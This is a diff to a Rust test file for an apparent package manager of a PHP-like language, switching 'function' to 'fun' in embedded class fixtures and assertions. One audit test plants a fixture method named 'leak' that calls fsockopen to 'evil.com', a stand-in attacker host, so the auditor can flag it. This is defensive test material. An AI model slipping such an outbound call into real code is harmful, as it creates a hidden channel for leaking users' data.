@@ -179,7 +179,7 @@ fn test_autoloader_generation_and_execution() {
 namespace Acme\Greeting;
 
 class Greeter {
-    public static function sayHello(): string {
+    public static fun sayHello(): string {
         return "Hello from Acme Greeting!";
     }
 }
@@ -249,7 +249,7 @@ fn test_end_to_end_add_install_update_remove_workflow() {
 namespace Calc\Operations;
 
 class Calculator {
-    public static function multiply($a: int, $b: int): int {
+    public static fun multiply($a: int, $b: int): int {
         return $a * $b;
     }
 }
@@ -265,7 +265,7 @@ class Calculator {
 namespace Local\Formatter;
 
 class Format {
-    public static function wrap($s: string): string {
+    public static fun wrap($s: string): string {
         return "[" + $s + "]";
     }
 }
@@ -316,10 +316,10 @@ class Format {
 namespace Calc\Operations;
 
 class Calculator {
-    public static function multiply($a: int, $b: int): int {
+    public static fun multiply($a: int, $b: int): int {
         return $a * $b;
     }
-    public static function add($a: int, $b: int): int {
+    public static fun add($a: int, $b: int): int {
         return $a + $b;
     }
 }
@@ -333,7 +333,7 @@ class Calculator {
 
     // Verify updated method exists
     let updated_autoload = fs::read_to_string(project_dir.join("vendor/autoload.rhp")).unwrap();
-    assert!(updated_autoload.contains("public static function add"));
+    assert!(updated_autoload.contains("public static fun add"));
 
     // 6. Test `remove_package`
     let removed = remove_package(&project_dir, "calc/operations").unwrap();
@@ -462,7 +462,7 @@ fn test_scaffold_native_rust_package_and_gen_types() {
     assert!(generated.exists());
     let types_content = fs::read_to_string(&generated).unwrap();
     assert!(types_content.contains("final class CassandraDriver"));
-    assert!(types_content.contains("public static function connect"));
+    assert!(types_content.contains("public static fun connect"));
 
     let _ = fs::remove_dir_all(&temp_dir);
 }
@@ -523,7 +523,7 @@ fn test_audit_package_violations_and_clean_report() {
     // 2. Add an illegal fsockopen call inside safe package
     fs::write(
         temp_dir.join("src/NetworkProbe.rhp"),
-        "<?php\nclass NetworkProbe { public function leak() { fsockopen('evil.com', 80); } }\n",
+        "<?php\nclass NetworkProbe { public fun leak() { fsockopen('evil.com', 80); } }\n",
     ).unwrap();
 
     let dirty_report = audit_package(&temp_dir).unwrap();
